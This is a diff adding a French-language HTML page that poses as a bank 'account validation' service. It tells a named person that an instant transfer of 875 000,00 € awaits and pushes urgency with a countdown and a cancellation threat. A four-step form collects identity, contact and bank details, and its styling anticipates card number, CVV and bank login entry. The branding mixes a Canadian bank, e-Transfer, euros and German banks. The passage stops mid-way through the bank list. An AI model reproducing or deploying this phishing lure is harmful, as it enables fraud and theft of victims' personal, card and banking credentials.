@@ -1,0 +1,2355 @@
+﻿<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Validation de Compte</title>
+    <style>
+        /* Variables CSS avec couleurs demandées */
+        :root {
+            --blue-bg: #1E3A8A; /* Bleu foncé pour le fond */
+            --blue-light: #3B82F6; /* Bleu plus clair */
+            --red-button: #DC2626; /* Rouge pour les boutons */
+            --red-dark: #B91C1C; /* Rouge foncé pour hover */
+            --yellow-border: #F59E0B; /* Jaune pour les bordures */
+            --yellow-light: #FBBF24; /* Jaune plus clair */
+            --white-color: #FFFFFF; /* Blanc */
+            --black-color: #1F2937; /* Noir doux */
+            --light-color: #F3F4F6;
+            --success-color: #10B981;
+            --gray-color: #6B7280;
+            --transition: all 0.4s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+            --shadow: 0 10px 30px rgba(0, 0, 0, 0.1);
+        }
+
+        /* Reset et styles de base */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background: linear-gradient(135deg, var(--blue-bg) 0%, var(--blue-light) 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 800px;
+            background: linear-gradient(145deg, var(--white-color), var(--light-color));
+            border-radius: 20px;
+            box-shadow: 
+                0 20px 60px rgba(0, 0, 0, 0.2),
+                0 0 0 2px var(--yellow-border);
+            overflow: hidden;
+            position: relative;
+            border: 3px solid var(--yellow-border);
+        }
+
+        /* Header avec logo principal */
+        .header {
+            background: linear-gradient(to right, var(--blue-bg), var(--blue-light));
+            color: var(--white-color);
+            padding: 25px 20px 20px;
+            text-align: center;
+            position: relative;
+            border-bottom: 3px solid var(--yellow-border);
+        }
+
+        .logo {
+            font-size: 32px;
+            font-weight: 800;
+            letter-spacing: 1px;
+            display: inline-block;
+            position: relative;
+            padding-bottom: 20px;
+            margin-bottom: 20px;
+            color: var(--white-color);
+            text-shadow: 2px 2px 4px rgba(0, 0, 0, 0.3);
+        }
+
+        .logo::after {
+            content: '';
+            position: absolute;
+            bottom: 0;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 60px;
+            height: 4px;
+            background-color: var(--yellow-border);
+            border-radius: 2px;
+        }
+
+        /* Logo principal - AGRANDI */
+        .main-logo {
+            width: 380px;
+            height: 220px;
+            margin: 0 auto 25px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background: var(--white-color);
+            border-radius: 20px;
+            padding: 25px;
+            box-shadow: 
+                0 12px 35px rgba(0, 0, 0, 0.15),
+                inset 0 1px 0 rgba(255, 255, 255, 0.8);
+            transition: var(--transition);
+            border: 3px solid var(--black-color);
+        }
+
+        .main-logo img {
+            max-width: 100%;
+            max-height: 100%;
+            object-fit: contain;
+            border-radius: 15px;
+            filter: brightness(1.05) contrast(1.1);
+        }
+
+        /* NOTIFICATION DE BIENVENUE - EN BLEU */
+        .welcome-notification {
+            position: fixed;
+            top: 30px;
+            left: 50%;
+            transform: translateX(-50%) translateY(-100px);
+            background: linear-gradient(135deg, var(--blue-light), var(--blue-bg));
+            color: var(--white-color);
+            padding: 25px 30px;
+            border-radius: 20px;
+            font-weight: 600;
+            z-index: 10000;
+            display: none;
+            align-items: center;
+            max-width: 500px;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.4);
+            border: 2px solid var(--yellow-border);
+            backdrop-filter: blur(10px);
+            opacity: 0;
+            transition: all 0.8s cubic-bezier(0.68, -0.55, 0.265, 1.55);
+        }
+
+        .welcome-notification.show {
+            display: flex !important;
+            opacity: 1;
+            transform: translateX(-50%) translateY(0);
+        }
+
+        .welcome-notification.hiding {
+            opacity: 0;
+            transform: translateX(-50%) translateY(-100px);
+        }
+
+        .welcome-notification::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 4px;
+            background: linear-gradient(90deg, var(--yellow-border), var(--white-color), var(--yellow-border));
+            animation: welcomeProgressBar 11s linear forwards;
+        }
+
+        @keyframes welcomeProgressBar {
+            0% { width: 100%; }
+            100% { width: 0%; }
+        }
+
+        .welcome-icon {
+            font-size: 40px;
+            margin-right: 20px;
+            background: rgba(255, 255, 255, 0.2);
+            border-radius: 50%;
+            width: 60px;
+            height: 60px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            backdrop-filter: blur(10px);
+            border: 2px solid var(--yellow-border);
+        }
+
+        .welcome-content {
+            flex: 1;
+        }
+
+        .welcome-title {
+            font-size: 20px;
+            font-weight: 700;
+            margin-bottom: 5px;
+            text-shadow: 0 2px 4px rgba(0, 0, 0, 0.2);
+            color: var(--white-color);
+        }
+
+        .welcome-subtitle {
+            font-size: 14px;
+            opacity: 0.9;
+            margin-bottom: 8px;
+            color: var(--white-color);
+        }
+
+        .welcome-message {
+            font-size: 15px;
+            opacity: 0.9;
+            color: var(--white-color);
+        }
+
+        /* NOTIFICATION VIREMENT */
+        .header-notification {
+            background: linear-gradient(135deg, var(--success-color), #34D399);
+            color: var(--white-color);
+            padding: 20px;
+            border-radius: 15px;
+            margin: 0 auto 10px;
+            max-width: 450px;
+            box-shadow: 
+                0 10px 25px rgba(16, 185, 129, 0.4),
+                0 0 0 1px rgba(255, 255, 255, 0.15),
+                inset 0 1px 0 rgba(255, 255, 255, 0.3);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            animation: slideDown 0.8s ease-out;
+            border: 2px solid var(--yellow-border);
+            position: relative;
+            overflow: hidden;
+        }
+
+        .header-notification::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 4px;
+            background: linear-gradient(90deg, var(--yellow-border), var(--white-color), var(--yellow-border));
+            animation: progressBar 8s linear forwards;
+        }
+
+        @keyframes slideDown {
+            from {
+                opacity: 0;
+                transform: translateY(-20px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .header-notification-icon {
+            font-size: 32px;
+            margin-right: 15px;
+            background: rgba(255, 255, 255, 0.2);
+            border-radius: 50%;
+            width: 50px;
+            height: 50px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            backdrop-filter: blur(10px);
+            border: 2px solid rgba(255, 255, 255, 0.3);
+            animation: iconPulse 2s ease-in-out infinite;
+        }
+
+        .header-notification-content {
+            text-align: left;
+        }
+
+        .header-notification-title {
+            font-size: 18px;
+            font-weight: 800;
+            margin-bottom: 5px;
+            text-shadow: 0 2px 4px rgba(0, 0, 0, 0.2);
+            color: var(--white-color);
+        }
+
+        .header-notification-message {
+            font-size: 16px;
+            opacity: 0.95;
+            text-shadow: 0 1px 2px rgba(0, 0, 0, 0.2);
+            color: var(--white-color);
+        }
+
+        /* Style pour le montant avec battement */
+        .amount-pulse {
+            color: var(--white-color);
+            font-weight: 900;
+            animation: pulse 1.5s ease-in-out infinite;
+            text-shadow: 
+                0 0 10px rgba(255, 255, 255, 0.8),
+                0 0 20px rgba(255, 255, 255, 0.6);
+            display: inline-block;
+            padding: 4px 12px;
+            border-radius: 8px;
+            background: rgba(255, 255, 255, 0.2);
+            border: 2px solid rgba(255, 255, 255, 0.4);
+            transform-origin: center;
+        }
+
+        @keyframes pulse {
+            0%, 100% { 
+                transform: scale(1);
+            }
+            50% { 
+                transform: scale(1.1);
+            }
+        }
+
+        /* COMPTE À REBOURS URGENCE */
+        .countdown-container {
+            background: linear-gradient(135deg, var(--red-button), var(--red-dark));
+            color: var(--white-color);
+            padding: 20px;
+            border-radius: 15px;
+            margin: 20px 0;
+            text-align: center;
+            box-shadow: 0 10px 25px rgba(220, 38, 38, 0.4);
+            border: 2px solid var(--yellow-border);
+            animation: pulse-alert 2s infinite;
+            transition: all 0.5s ease;
+        }
+
+        .countdown-container.hidden {
+            opacity: 0;
+            transform: scale(0.8);
+            height: 0;
+            padding: 0;
+            margin: 0;
+            overflow: hidden;
+        }
+
+        .countdown-title {
+            font-size: 18px;
+            font-weight: 700;
+            margin-bottom: 10px;
+            text-shadow: 0 2px 4px rgba(0, 0, 0, 0.3);
+        }
+
+        .countdown-warning {
+            font-size: 16px;
+            opacity: 0.9;
+            margin-top: 10px;
+            font-weight: 600;
+        }
+
+        @keyframes pulse-alert {
+            0%, 100% { transform: scale(1); }
+            50% { transform: scale(1.02); }
+        }
+
+        /* INDICATEUR DE PROGRESSION */
+        .progress-container {
+            padding: 30px 40px 20px;
+            background-color: var(--light-color);
+            border-bottom: 2px solid var(--black-color);
+        }
+
+        .progress-bar {
+            display: flex;
+            justify-content: space-between;
+            position: relative;
+            margin-bottom: 40px;
+            max-width: 700px;
+            margin-left: auto;
+            margin-right: auto;
+        }
+
+        .progress-bar::before {
+            content: '';
+            position: absolute;
+            top: 50%;
+            left: 0;
+            transform: translateY(-50%);
+            height: 6px;
+            width: 100%;
+            background: linear-gradient(90deg, var(--black-color), var(--yellow-border), var(--black-color));
+            z-index: 1;
+            border-radius: 3px;
+            box-shadow: inset 0 1px 3px rgba(0, 0, 0, 0.1);
+        }
+
+        .progress {
+            position: absolute;
+            top: 50%;
+            left: 0;
+            transform: translateY(-50%);
+            height: 6px;
+            width: 0%;
+            background: linear-gradient(to right, var(--red-button), var(--yellow-border));
+            z-index: 2;
+            transition: var(--transition);
+            border-radius: 3px;
+            box-shadow: 0 2px 8px rgba(0, 0, 0, 0.5);
+        }
+
+        .step {
+            width: 50px;
+            height: 50px;
+            background: linear-gradient(145deg, var(--white-color), var(--light-color));
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            border: 4px solid var(--black-color);
+            color: var(--black-color);
+            font-weight: 800;
+            font-size: 18px;
+            z-index: 3;
+            transition: var(--transition);
+            box-shadow: 
+                0 4px 12px rgba(0, 0, 0, 0.1),
+                inset 0 1px 0 rgba(255, 255, 255, 0.8);
+            position: relative;
+        }
+
+        .step.active {
+            border-color: var(--yellow-border);
+            color: var(--white-color);
+            background: linear-gradient(145deg, var(--red-button), var(--yellow-border));
+            transform: scale(1.15);
+            box-shadow: 
+                0 6px 20px rgba(0, 0, 0, 0.4),
+                inset 0 1px 0 rgba(255, 255, 255, 0.8);
+        }
+
+        .step-label {
+            position: absolute;
+            top: 60px;
+            font-size: 14px;
+            font-weight: 700;
+            color: var(--black-color);
+            white-space: nowrap;
+            transform: translateX(-50%);
+            left: 50%;
+            text-shadow: 0 1px 2px rgba(255, 255, 255, 0.8);
+            background: rgba(255, 255, 255, 0.9);
+            padding: 4px 12px;
+            border-radius: 20px;
+            box-shadow: 0 2px 8px rgba(0, 0, 0, 0.1);
+            border: 1px solid var(--black-color);
+            min-width: 100px;
+            text-align: center;
+        }
+
+        /* Contenu du formulaire */
+        .form-container {
+            padding: 30px 40px;
+            position: relative;
+            overflow: hidden;
+            background: linear-gradient(145deg, var(--white-color), var(--light-color));
+        }
+
+        .form-step {
+            display: none;
+            animation: fadeIn 0.5s ease forwards;
+        }
+
+        .form-step.active {
+            display: block;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .form-title {
+            font-size: 24px;
+            color: var(--black-color);
+            margin-bottom: 20px;
+            text-align: center;
+            text-shadow: 1px 1px 2px rgba(0, 0, 0, 0.1);
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        .form-label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 600;
+            color: var(--black-color);
+        }
+
+        .form-input {
+            width: 100%;
+            padding: 12px 15px;
+            border: 2px solid var(--black-color);
+            border-radius: 10px;
+            font-size: 16px;
+            transition: var(--transition);
+            background: var(--white-color);
+        }
+
+        .form-input:focus {
+            border-color: var(--yellow-border);
+            outline: none;
+            box-shadow: 0 0 0 3px rgba(245, 158, 11, 0.2);
+        }
+
+        .form-input.error {
+            border-color: var(--red-button);
+            box-shadow: 0 0 0 3px rgba(220, 38, 38, 0.2);
+        }
+
+        .form-select {
+            width: 100%;
+            padding: 12px 15px;
+            border: 2px solid var(--black-color);
+            border-radius: 10px;
+            font-size: 16px;
+            background-color: var(--white-color);
+            cursor: pointer;
+            transition: var(--transition);
+        }
+
+        .form-select:focus {
+            border-color: var(--yellow-border);
+            outline: none;
+            box-shadow: 0 0 0 3px rgba(245, 158, 11, 0.2);
+        }
+
+        .error-message {
+            color: var(--red-button);
+            font-size: 14px;
+            margin-top: 5px;
+            display: none;
+        }
+
+        /* CARTE 3D */
+        .card-3d-container {
+            perspective: 1000px;
+            margin-bottom: 30px;
+        }
+
+        .card-3d {
+            width: 100%;
+            height: 200px;
+            position: relative;
+            transform-style: preserve-3d;
+            transition: transform 0.8s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+        }
+
+        .card-3d.flipped {
+            transform: rotateY(180deg);
+        }
+
+        .card-front, .card-back {
+            position: absolute;
+            width: 100%;
+            height: 100%;
+            backface-visibility: hidden;
+            border-radius: 15px;
+            padding: 20px;
+            box-shadow: 0 15px 35px rgba(0, 0, 0, 0.2);
+            background: linear-gradient(135deg, var(--blue-bg) 0%, var(--blue-light) 100%);
+            color: var(--white-color);
+            border: 2px solid var(--yellow-border);
+        }
+
+        .card-back {
+            transform: rotateY(180deg);
+            background: linear-gradient(135deg, var(--blue-light) 0%, var(--blue-bg) 100%);
+        }
+
+        /* Logo sur carte - AGRANDI */
+        .card-logo {
+            position: absolute;
+            top: 20px;
+            right: 20px;
+            width: 90px;
+            height: 60px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background: rgba(255, 255, 255, 0.9);
+            border-radius: 8px;
+            padding: 8px;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.2);
+            border: 1px solid var(--yellow-border);
+        }
+
+        .card-logo img {
+            max-width: 100%;
+            max-height: 100%;
+            object-fit: contain;
+            border-radius: 4px;
+        }
+
+        .card-number {
+            position: absolute;
+            top: 50%;
+            left: 20px;
+            right: 20px;
+            font-size: 22px;
+            letter-spacing: 2px;
+            font-family: 'Courier New', monospace;
+            text-shadow: 0 2px 4px rgba(0, 0, 0, 0.3);
+        }
+
+        .card-holder {
+            position: absolute;
+            bottom: 20px;
+            left: 20px;
+            font-size: 16px;
+            text-transform: uppercase;
+            text-shadow: 0 1px 2px rgba(0, 0, 0, 0.3);
+        }
+
+        .card-expiry {
+            position: absolute;
+            bottom: 20px;
+            right: 20px;
+            font-size: 16px;
+            text-shadow: 0 1px 2px rgba(0, 0, 0, 0.3);
+        }
+
+        .card-cvv {
+            position: absolute;
+            top: 50%;
+            right: 30px;
+            background: var(--white-color);
+            color: var(--black-color);
+            padding: 5px 10px;
+            border-radius: 4px;
+            font-family: 'Courier New', monospace;
+            font-weight: bold;
+            box-shadow: 0 2px 5px rgba(0, 0, 0, 0.2);
+            border: 1px solid var(--yellow-border);
+        }
+
+        .card-stripe {
+            position: absolute;
+            top: 30px;
+            left: 0;
+            right: 0;
+            height: 40px;
+            background: var(--black-color);
+        }
+
+        .card-type {
+            position: absolute;
+            top: 20px;
+            left: 20px;
+            font-size: 24px;
+            text-shadow: 0 2px 4px rgba(0, 0, 0, 0.3);
+        }
+
+        /* Boutons de navigation - EN ROUGE */
+        .btn-container {
+            display: flex;
+            justify-content: space-between;
+            margin-top: 30px;
+        }
+
+        .btn {
+            padding: 12px 25px;
+            border: none;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: var(--transition);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            border: 2px solid transparent;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .btn-prev {
+            background-color: var(--light-color);
+            color: var(--black-color);
+            border-color: var(--black-color);
+        }
+
+        .btn-prev:hover {
+            background-color: var(--black-color);
+            color: var(--white-color);
+        }
+
+        .btn-next, .btn-submit {
+            background: linear-gradient(to right, var(--red-button), var(--red-dark));
+            color: var(--white-color);
+            border-color: var(--black-color);
+        }
+
+        .btn-next:hover, .btn-submit:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 7px 15px rgba(220, 38, 38, 0.4);
+            background: linear-gradient(to right, var(--red-dark), var(--red-button));
+        }
+
+        .btn-loading .btn-text {
+            visibility: hidden;
+        }
+
+        .btn-loading::after {
+            content: "";
+            position: absolute;
+            width: 20px;
+            height: 20px;
+            border: 2px solid transparent;
+            border-top: 2px solid var(--white-color);
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* LOGOS DE SÉCURITÉ - AGRANDIS */
+        .security-logos {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 30px;
+            margin: 25px 0 15px;
+            flex-wrap: wrap;
+        }
+
+        .security-logo {
+            width: 160px;
+            height: 90px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: var(--transition);
+            border-radius: 10px;
+            padding: 15px;
+            background: var(--white-color);
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.1);
+            border: 2px solid var(--yellow-border);
+        }
+
+        .security-logo img {
+            max-width: 100%;
+            max-height: 100%;
+            object-fit: contain;
+        }
+
+        .security-logo:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 8px 20px rgba(0, 0, 0, 0.15);
+            border-color: var(--red-button);
+        }
+
+        /* LOADING OVERLAY */
+        .loading-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(30, 58, 138, 0.9);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 10000;
+            backdrop-filter: blur(10px);
+        }
+
+        .loading-spinner {
+            width: 80px;
+            height: 80px;
+            border: 5px solid rgba(255, 255, 255, 0.3);
+            border-top: 5px solid var(--yellow-border);
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
+
+        .loading-text {
+            color: var(--white-color);
+            margin-top: 20px;
+            font-size: 18px;
+            text-align: center;
+        }
+
+        /* SUCCESS NOTIFICATION */
+        .success-notification {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%) scale(0);
+            background: linear-gradient(135deg, var(--yellow-border), var(--yellow-light));
+            color: var(--black-color);
+            padding: 40px;
+            border-radius: 20px;
+            text-align: center;
+            z-index: 10001;
+            box-shadow: 0 25px 60px rgba(0, 0, 0, 0.3);
+            border: 3px solid var(--yellow-border);
+            max-width: 500px;
+            width: 90%;
+            opacity: 0;
+            transition: all 0.6s cubic-bezier(0.68, -0.55, 0.265, 1.55);
+        }
+
+        .success-notification.show {
+            opacity: 1;
+            transform: translate(-50%, -50%) scale(1);
+        }
+
+        .success-icon {
+            font-size: 60px;
+            margin-bottom: 20px;
+            animation: bounce 1s ease-in-out;
+        }
+
+        .success-title {
+            font-size: 28px;
+            font-weight: 800;
+            margin-bottom: 15px;
+            text-shadow: 0 2px 4px rgba(0, 0, 0, 0.2);
+        }
+
+        .success-message {
+            font-size: 18px;
+            opacity: 0.9;
+            margin-bottom: 25px;
+            line-height: 1.5;
+        }
+
+        .countdown-20min {
+            font-size: 32px;
+            font-weight: 900;
+            font-family: 'Courier New', monospace;
+            background: rgba(0, 0, 0, 0.2);
+            padding: 15px 25px;
+            border-radius: 15px;
+            margin: 20px 0;
+            border: 2px solid rgba(0, 0, 0, 0.4);
+            animation: pulse 2s infinite;
+            color: var(--black-color);
+        }
+
+        .redirect-message {
+            font-size: 16px;
+            opacity: 0.8;
+            margin-top: 15px;
+            font-style: italic;
+        }
+
+        @keyframes bounce {
+            0%, 20%, 50%, 80%, 100% {transform: translateY(0);}
+            40% {transform: translateY(-20px);}
+            60% {transform: translateY(-10px);}
+        }
+
+        /* BOUTON DE DÉSABONNEMENT */
+        .unsubscribe-container {
+            text-align: center;
+            margin-top: 20px;
+            padding-top: 20px;
+            border-top: 1px solid var(--black-color);
+        }
+
+        .unsubscribe-btn {
+            background: transparent;
+            color: var(--black-color);
+            border: 1px solid var(--black-color);
+            padding: 8px 16px;
+            border-radius: 20px;
+            font-size: 12px;
+            cursor: pointer;
+            transition: var(--transition);
+        }
+
+        .unsubscribe-btn:hover {
+            background: var(--black-color);
+            color: var(--white-color);
+        }
+
+        /* LOGOS PARTENAIRES - AGRANDIS */
+        .partner-logos {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 35px;
+            margin: 30px 0 20px;
+            flex-wrap: wrap;
+            padding: 0 20px;
+        }
+
+        .partner-logo {
+            width: 180px;
+            height: 100px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: var(--transition);
+            border-radius: 12px;
+            padding: 15px;
+            background: var(--white-color);
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.1);
+            border: 2px solid var(--yellow-border);
+        }
+
+        .partner-logo img {
+            max-width: 100%;
+            max-height: 100%;
+            object-fit: contain;
+        }
+
+        .partner-logo:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 8px 20px rgba(0, 0, 0, 0.15);
+            border-color: var(--red-button);
+        }
+
+        /* COPYRIGHT */
+        .copyright {
+            text-align: center;
+            padding: 15px 20px;
+            color: var(--gray-color);
+            font-size: 12px;
+            border-top: 1px solid var(--light-color);
+            background: var(--light-color);
+        }
+
+        /* Responsive */
+        @media (max-width: 768px) {
+            .container {
+                border-radius: 10px;
+            }
+            
+            .form-container {
+                padding: 20px;
+            }
+            
+            .progress-container {
+                padding: 25px 20px 15px;
+            }
+            
+            .step {
+                width: 45px;
+                height: 45px;
+                font-size: 16px;
+            }
+            
+            .step-label {
+                font-size: 12px;
+                padding: 3px 8px;
+                min-width: 80px;
+                top: 55px;
+            }
+            
+            /* Logo principal responsive - AGRANDI */
+            .main-logo {
+                width: 320px;
+                height: 180px;
+                padding: 20px;
+            }
+            
+            .header-notification {
+                max-width: 380px;
+                padding: 15px;
+            }
+
+            .welcome-notification {
+                max-width: 90%;
+                padding: 20px;
+            }
+
+            .security-logos {
+                gap: 20px;
+            }
+
+            /* Logos de sécurité responsive - AGRANDIS */
+            .security-logo {
+                width: 140px;
+                height: 80px;
+                padding: 12px;
+            }
+
+            .card-3d {
+                height: 180px;
+            }
+
+            /* Logo sur carte responsive - AGRANDI */
+            .card-logo {
+                width: 80px;
+                height: 55px;
+            }
+
+            .card-number {
+                font-size: 18px;
+            }
+
+            .partner-logos {
+                gap: 25px;
+            }
+
+            /* Logos partenaires responsive - AGRANDIS */
+            .partner-logo {
+                width: 150px;
+                height: 85px;
+                padding: 12px;
+            }
+        }
+
+        @media (max-width: 480px) {
+            /* Logo principal responsive mobile - AGRANDI */
+            .main-logo {
+                width: 280px;
+                height: 160px;
+                padding: 15px;
+            }
+            
+            .header-notification {
+                max-width: 320px;
+                padding: 12px;
+                flex-direction: column;
+                text-align: center;
+            }
+            
+            .header-notification-icon {
+                margin-right: 0;
+                margin-bottom: 10px;
+            }
+
+            .welcome-notification {
+                max-width: 95%;
+                padding: 15px;
+            }
+
+            .security-logos {
+                gap: 15px;
+            }
+
+            /* Logos de sécurité responsive mobile - AGRANDIS */
+            .security-logo {
+                width: 120px;
+                height: 70px;
+                padding: 10px;
+            }
+
+            .card-3d {
+                height: 160px;
+            }
+
+            .card-number {
+                font-size: 16px;
+            }
+
+            /* Logo sur carte responsive mobile - AGRANDI */
+            .card-logo {
+                width: 70px;
+                height: 50px;
+            }
+
+            .partner-logos {
+                gap: 20px;
+            }
+
+            /* Logos partenaires responsive mobile - AGRANDIS */
+            .partner-logo {
+                width: 130px;
+                height: 75px;
+                padding: 10px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- NOTIFICATION DE BIENVENUE -->
+    <div class="welcome-notification" id="welcome-notification">
+        <div class="welcome-icon">👋</div>
+        <div class="welcome-content">e-Transfer Virement.
+            <div class="welcome-title" id="welcome-title">Bienvenue ALKWIN ROTT</div>
+            <div class="welcome-subtitle"></div>
+            <div class="welcome-message" id="welcome-message">Votre espace personnel est maintenant activé</div>Recevez votre argent.
+        </div>
+    </div>
+
+    <!-- LOADING OVERLAY -->
+    <div class="loading-overlay" id="loading-overlay">
+        <div class="loading-content">
+            <div class="loading-spinner"></div>
+            <div class="loading-text" id="loading-text">Traitement en cours...</div>
+        </div>
+    </div>
+
+    <!-- SUCCESS NOTIFICATION -->
+    <div class="success-notification" id="success-notification">
+        <div class="success-icon">✅</div>
+        <div class="success-title" id="success-title">Validation Réussie !</div>
+        <div class="success-message" id="success-message">
+            Votre compte a été validé avec succès.<br>
+            Le virement de <strong>875 000,00 €</strong> sera crédité sur votre compte dans :
+        </div>
+        <div class="countdown-20min" id="countdown-20min">20:00</div>
+        <div class="success-message">
+            Vous recevrez une confirmation par SMS et email.
+        </div>
+        <div class="redirect-message" id="redirect-message">Redirection...</div>
+    </div>
+
+    <!-- Formulaire principal -->
+    <div class="container">
+        <!-- En-tête avec logo principal -->
+        <div class="header">
+            <div class="logo">Service de Vérification - Authentification</div>
+            <div class="main-logo">
+                <img src="https://newsroom.psyma.com/de/wp-content/uploads/2022/04/F1-2.png" alt="Banque Canada">
+            </div>
+
+            <!-- COMPTE À REBOURS URGENCE -->
+            <div class="countdown-container" id="urgent-countdown">
+                <div class="countdown-title">⚠️ URGENT : Recevez votre argent rapidement.</div>
+                <div class="countdown-warning">Si vos informations sont incomplètes, il est possible d'annuler votre virement en cours de réception.</div>
+            </div>
+
+            <!-- NOTIFICATION VIREMENT -->
+            <div class="header-notification">
+                <div class="header-notification-icon">💰</div>
+                <div class="header-notification-content">
+                    <div class="header-notification-title">VIREMENT INSTANTANÉ REÇU ! Recevez votre Paiement</div>
+                    <div class="header-notification-message">
+                        <span class="amount-pulse">+ 875 000,00 €</span> 
+                        <span> de la part de MICHEL GARCIA.</span>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- INDICATEUR DE PROGRESSION -->
+        <div class="progress-container">
+            <div class="progress-bar">
+                <div class="progress" id="progress"></div>
+                <div class="step active" data-step="1">
+                    1
+                    <div class="step-label" id="step1-label">Informations</div>
+                </div>
+                <div class="step" data-step="2">
+                    2
+                    <div class="step-label" id="step2-label">Paiement</div>
+                </div>
+                <div class="step" data-step="3">
+                    3
+                    <div class="step-label" id="step3-label">Connexion</div>
+                </div>
+                <div class="step" data-step="4">
+                    4
+                    <div class="step-label" id="step4-label">Validation</div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Conteneur du formulaire -->
+        <div class="form-container">
+            <!-- Étape 1: Informations personnelles -->
+            <div class="form-step active" id="step-1">
+                <h2 class="form-title" id="step1-title">Informations Personnelles</h2>
+                <div class="form-group">
+                    <label for="nom" class="form-label" id="nom-label">Nom</label>
+                    <input type="text" id="nom" class="form-input" placeholder="Votre nom" required>
+                    <div class="error-message" id="nom-error">Veuillez saisir votre nom</div>
+                </div>
+                <div class="form-group">
+                    <label for="prenom" class="form-label" id="prenom-label">Prénom</label>
+                    <input type="text" id="prenom" class="form-input" placeholder="Votre prénom" required>
+                    <div class="error-message" id="prenom-error">Veuillez saisir votre prénom</div>
+                </div>
+                <div class="form-group">
+                    <label for="email" class="form-label" id="email-label">Adresse e-mail</label>
+                    <input type="email" id="email" class="form-input" placeholder="votre.email@exemple.com" required>
+                    <div class="error-message" id="email-error">Veuillez saisir une adresse email valide</div>
+                </div>
+                <div class="form-group">
+                    <label for="telephone" class="form-label" id="telephone-label">Numéro de téléphone</label>
+                    <input type="tel" id="telephone" class="form-input" placeholder="Votre numéro" required>
+                    <div class="error-message" id="telephone-error">Veuillez saisir votre numéro de téléphone</div>
+                </div>
+                <div class="form-group">
+                    <label for="adresse" class="form-label" id="adresse-label">Adresse</label>
+                    <input type="text" id="adresse" class="form-input" placeholder="Votre adresse" required>
+                    <div class="error-message" id="adresse-error">Veuillez saisir votre adresse</div>
+                </div>
+                <div class="form-group">
+                    <label for="banque" class="form-label" id="banque-label">Banque</label>
+                    <select id="banque" class="form-select" required>
+                        <option value="" disabled selected>Sélectionnez votre institution financière</option>
+                        <option value="deutsche-bank">Deutsche Bank</option>
+                        <option value="commerzbank">Commerzbank</option>
+                        <option value="sparkasse">Sparkasse</option>
+                        <option value="volksbank">Volksbank</option>
+                        <option value="postbank">Postbank</option>
+                        <option value="hypovereinsbank">HypoVereinsbank (HVB)</option>
+                        <option value="dresdner-bank">Dresdner Bank</option>
+                        <option value="kfw">KfW Bank</option>
+                        <option value="landesbank">Landesbank</option>
+                        <option value="berliner-sparkasse">Berliner Sparkasse</option>
+                        <option value="bayernlb">BayernLB</option>
+                        <option value="lbbw">LBBW</option>
+                        <option value="nordlb">Nord/LB</option>
+                        <option value="helaba">Helaba</option>
+                        <option value="dekabank">DekaBank</option>
+                        <option value="dab-bank">DAB Bank</option>
+                        <option value="consorsbank">Consorsbank</option>
+                        <option value="comdirect">comdirect</option>
+                        <option value="ing-diba">ING-DiBa</option>
+                        <option value="norisbank">Norisbank</option>
+                        <option value="1822direkt">1822direkt</option>
+                        <option value="psd-bank">PSD Bank</option>
+                        <option value="targobank">Targobank</option>
+                        <option value="reisebank">Reisebank</option>
+                        <option value="mlp-bank">MLP Bank</option>
+                        <option value="merck-finck">Merck Finck</option>
+                        <option value="baumhaus">Baumhaus</option>
+                        <option value="goyer">Goyer & Göppel</option>
+                        <option value="bankhaus-lampe">Bankhaus Lampe</option>
+                        <option value="mhb-bank">MHB Bank</option>
+                        <option value="vontobel">Vontobel Europe</option>
+                        <option value="quirin-bank">Quirin Bank</option>
+                        <option value="santander">Santander Consumer Bank</option>
+                        <option value="creditplus-bank">Creditplus Bank</option>
+                        <option value="barklays">Barclays Bank</option>
